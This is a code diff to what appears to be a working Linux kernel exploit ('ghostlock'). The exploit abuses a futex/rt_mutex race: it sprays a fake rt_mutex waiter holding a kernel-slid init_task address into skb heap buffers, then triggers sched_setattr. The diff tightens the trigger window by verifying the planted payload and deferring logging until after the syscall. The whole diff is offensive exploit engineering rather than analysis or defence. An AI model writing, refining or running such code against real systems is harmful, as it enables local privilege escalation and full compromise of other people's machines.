@@ -7,6 +7,9 @@
 #include "race/threads.hpp"
 
 #include "attack/ops.hpp"
+#include "attack/write_guard.hpp"
+#include "kernel/target.h"
+#include "profile/accessors.hpp"
 #include "profile/model.h"
 #include "route/route_controller.h"
 #include "route/route_policy.hpp"
@@ -314,18 +317,112 @@ namespace ghostlock::race {
                         race->consumer_inflight.store(0);
                         break;
                     }
-                    pr_info("[route] trigger_diag tag=sched_setattr tid=%d "
-                            "nice=%d call=%d "
-                            "wait_futex=%u target_futex=%u chain_futex=%u "
-                            "owner_chain_done=%d requeue_errno=%d "
-                            "pi_blocked_on=%d elapsed_ms=%lld\n",
-                            tid, consumer_nice, race->consumer_calls.load(),
-                            race->wait_futex, race->target_futex,
-                            race->chain_futex, race->owner_chain_done.load(),
-                            race->requeue_errno.load(),
-                            race->requeue_errno.load() == EDEADLK ? 1 : 0,
-                            elapsed_since_ms(race->run_start_ms.load()));
-                    long sched_ret = support::sched_setattr_tid(tid, consumer_nice);
+                    /* pass6.6 atomic arm (DIAGNOSIS11 §4): from the final
+                     * integrity re-read to the sched_setattr syscall there is
+                     * NO syscall - only pure memory and vDSO clock_gettime.
+                     * The trigger stamp is buffered and flushed after the
+                     * trigger, so the unmonitored deposit->trigger window
+                     * shrinks to the re-read->arm delta. */
+                    /* [CRITICAL-BEGIN] pass6.6: the host test asserts this
+                     * region contains no I/O call. */
+                    const long long t_reread = support::trial_now_us();
+                    const uintptr_t plant_sbase =
+                            session::g_exploit_session.heap.current.base;
+                    const long long plant_delta =
+                            static_cast<long long>(
+                                    session::g_exploit_session.heap.current
+                                            .fake_w0 - plant_sbase) -
+                            static_cast<long long>(kernel::W0_OFF);
+                    const uintptr_t plant_lock =
+                            race->armed_lock_slot.load();
+                    const uintptr_t plant_node =
+                            race->armed_lock_node.load();
+                    const memory::RtMutexPlantSpec plant_spec{
+                            plant_sbase, plant_lock, plant_node,
+                            plant_node != 0
+                                    ? plant_node
+                                    : session::g_exploit_session.heap.current
+                                              .fake_w0,
+                            static_cast<uintptr_t>(
+                                    ghostlock::profile::slide_init_task()),
+                            static_cast<uint32_t>(kernel::FAKE_WAITER_PRIO),
+                            plant_delta};
+                    memory::RtMutexPlantCheck plant_chk{0, "ok", true};
+                    {
+                        const unsigned char *pb =
+                                session::g_exploit_session.heap.skb_buffer
+                                        .get();
+                        if (pb == nullptr) {
+                            plant_chk = {0, "chunk", false};
+                        } else {
+                            for (std::size_t c = 0; c < attack::kPayloadChunks;
+                                 c++) {
+                                plant_chk = memory::check_rt_mutex_plant(
+                                        {reinterpret_cast<const std::byte *>(
+                                                 pb) +
+                                                 c * attack::kPayloadChunkSize,
+                                         attack::kPayloadChunkSize},
+                                        plant_spec);
+                                if (!plant_chk.ok) break;
+                            }
+                        }
+                    }
+                    long sched_ret = -1;
+                    int sched_errno = 0;
+                    long long t_arm = 0;
+                    long long t_after = 0;
+                    char trig_line[256];
+                    trig_line[0] = 0;
+                    if (plant_chk.ok) {
+                        /* stamp (buffered) -> arm: the freshest snapshot */
+                        (void) snprintf(
+                                trig_line, sizeof(trig_line),
+                                "[route] trigger_diag tag=sched_setattr tid=%d "
+                                "nice=%d call=%d wait_futex=%u target_futex=%u "
+                                "chain_futex=%u owner_chain_done=%d "
+                                "requeue_errno=%d pi_blocked_on=%d "
+                                "elapsed_ms=%lld",
+                                tid, consumer_nice,
+                                race->consumer_calls.load(), race->wait_futex,
+                                race->target_futex, race->chain_futex,
+                                race->owner_chain_done.load(),
+                                race->requeue_errno.load(),
+                                race->requeue_errno.load() == EDEADLK ? 1 : 0,
+                                elapsed_since_ms(race->run_start_ms.load()));
+                        t_arm = support::trial_now_us();
+                        sched_ret = support::sched_setattr_raw(tid, consumer_nice);
+                        sched_errno = errno;
+                        t_after = support::trial_now_us();
+                    }
+                    /* [CRITICAL-END] */
+                    if (!plant_chk.ok) {
+                        /* no syscall was issued: end the attempt cleanly */
+                        pr_warning("PLANT_RECYCLED field=%s lock=%016zx "
+                                   "off=%zu\n",
+                                   plant_chk.field, (size_t) plant_lock,
+                                   plant_chk.off);
+                        pr_warning("TRIGGER-GUARD ABORT attempt=%d "
+                                   "reason=plant-recycled requeue_errno=%d\n",
+                                   seq, race->requeue_errno.load());
+                        race->consumer_go.store(0);
+                        race->consumer_inflight.store(0);
+                        break;
+                    }
+                    /* flush the buffered stamp, then the uniform audit and
+                     * the measured deltas (deposit -> re-read -> arm). */
+                    pr_info("%s\n", trig_line);
+                    pr_info("SYSPOST tag=sched_setattr ret=%ld errno=%d "
+                            "t=%lldus\n",
+                            sched_ret, sched_errno, t_after);
+                    pr_info("ARM_TIMING deposit_to_reread_us=%lld "
+                            "reread_to_arm_us=%lld trigger_us=%lld\n",
+                            t_reread - race->armed_deposit_us.load(),
+                            t_arm - t_reread, t_after - t_arm);
+                    if (sched_ret != 0) {
+                        pr_error("sched_setattr(%d,BATCH,nice=%d) ret=%ld "
+                                 "errno=%d\n",
+                                 tid, consumer_nice, sched_ret, sched_errno);
+                    }
                     if (sched_ret == 0) race->consumer_success.fetch_add(1);
                     race->consumer_inflight.store(0);
                     calls_this_seq++;
